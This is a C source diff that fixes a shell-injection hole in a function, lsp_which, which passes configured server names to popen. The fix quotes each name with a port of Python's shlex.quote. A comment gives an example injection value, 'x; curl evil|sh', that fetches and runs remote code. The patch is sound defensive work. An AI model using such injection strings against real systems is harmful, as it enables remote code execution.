@@ -5,6 +5,8 @@
  */
 #define _POSIX_C_SOURCE 200809L
 #define _GNU_SOURCE
+/* shlex.quote port (gated 20/20 against live python). */
+#include "noc_w5_hermesconst_b6148b.h"
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
@@ -41,7 +43,11 @@ char *lsp_which(const char *names_arg) {
          tok = strtok_r(NULL, "\t", &save)) {
         if (!*tok) continue;
         char cmd[1024];
-        snprintf(cmd, sizeof(cmd), "command -v %s 2>/dev/null", tok);
+        /* tok comes from a configured server entry; unquoted it is a shell injection point
+         * ("x; curl evil|sh"). shlex.quote port, gated 20/20 against live python. */
+        char *qtok = hcsstuck_shlex_quote(tok);
+        snprintf(cmd, sizeof(cmd), "command -v %s 2>/dev/null", qtok ? qtok : "");
+        free(qtok);
         FILE *fp = popen(cmd, "r");
         if (fp) {
             char buf[1024];
